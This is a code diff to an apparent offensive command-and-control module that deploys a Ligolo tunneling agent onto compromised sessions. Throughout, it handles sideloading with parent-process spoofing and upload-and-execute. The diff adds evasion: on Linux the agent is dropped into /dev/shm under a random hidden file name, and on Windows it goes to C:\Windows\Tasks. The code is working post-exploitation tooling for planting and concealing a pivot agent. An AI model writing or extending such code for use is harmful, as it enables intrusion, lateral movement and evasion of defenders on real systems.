@@ -12,7 +12,8 @@ from pathlib import Path
 
 from .base import (
     BaseOperation, upload_overwrite, sideload_with_params,
-    resolve_ppid, parse_process_params,
+    resolve_ppid, parse_process_params, get_target_obj,
+    fmt_sideload,
 )
 
 
@@ -30,6 +31,8 @@ async def deploy_ligolo(op_id: str, session_id: str, params: dict):
     op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
+    import secrets
+
     exec_method = params.get("exec_method", "sideload")
     filepath = params.get("filepath", "").strip()
     insecure = params.get("insecure", "")
@@ -46,14 +49,18 @@ async def deploy_ligolo(op_id: str, session_id: str, params: dict):
     # Build arguments list
     args_parts = []
     if insecure and insecure not in ("false", "0", "off"):
-        args_parts.append("--insecure")
+        args_parts.append("-insecure")
 
     agent_data = agent_path.read_bytes()
     op.log(f"Loaded agent ({len(agent_data)} bytes) from {agent_path.name}")
 
     # Detect platform from session OS
-    session_os = (session.OS or "").lower()
+    session_os = (getattr(get_target_obj(session), "OS", "") or "").lower()
     is_linux = "linux" in session_os
+
+    # Linux only supports upload-execute
+    if is_linux:
+        exec_method = "upload-execute"
 
     # Parse process spoofing parameters
     proc = parse_process_params(params)
@@ -61,10 +68,11 @@ async def deploy_ligolo(op_id: str, session_id: str, params: dict):
     if exec_method == "sideload":
         ppid = await resolve_ppid(session, proc["ppid"])
         proc_args_str = " ".join(proc["process_args"])
-        op.log(f"Process config: {proc['process']} {proc_args_str} (PPID: {proc['ppid']} -> {ppid or 'none'})")
+        op.log_spoof(proc["process"], proc_args_str, proc["ppid"], ppid)
 
         arguments = " ".join(args_parts)
-        op.log(f"[*] sideload --keep-alive -p {proc['process']} -- {agent_path.name} {arguments}".rstrip())
+        sideload_cmd = fmt_sideload(agent_path.name, arguments, ppid, proc["process"], proc["process_args"])
+        op.log(f"[*] {sideload_cmd} --keep-alive")
         try:
             result = await sideload_with_params(
                 session,
@@ -84,15 +92,17 @@ async def deploy_ligolo(op_id: str, session_id: str, params: dict):
             op.log(f"sideload failed: {e}", level="error")
 
     elif exec_method == "upload-execute":
-        # Platform-aware upload directory
+        # Platform-aware upload directory with obfuscated name on Linux
         if is_linux:
-            remote_path = f"/dev/shm/{agent_path.name}"
+            obf_name = secrets.token_hex(6)
+            remote_path = f"/dev/shm/.{obf_name}"
         else:
             remote_path = f"C:\\Windows\\Tasks\\{agent_path.name}"
 
+        upload_timeout = max(300, len(agent_data) // 10000)
         op.log_cmd("upload", agent_path.name, dest=remote_path)
         try:
-            await upload_overwrite(session, remote_path, agent_data)
+            await upload_overwrite(session, remote_path, agent_data, timeout=upload_timeout)
             op.log(f"Uploaded {agent_path.name} to {remote_path}")
         except Exception as e:
             op.log(f"Upload failed: {e}", level="error")
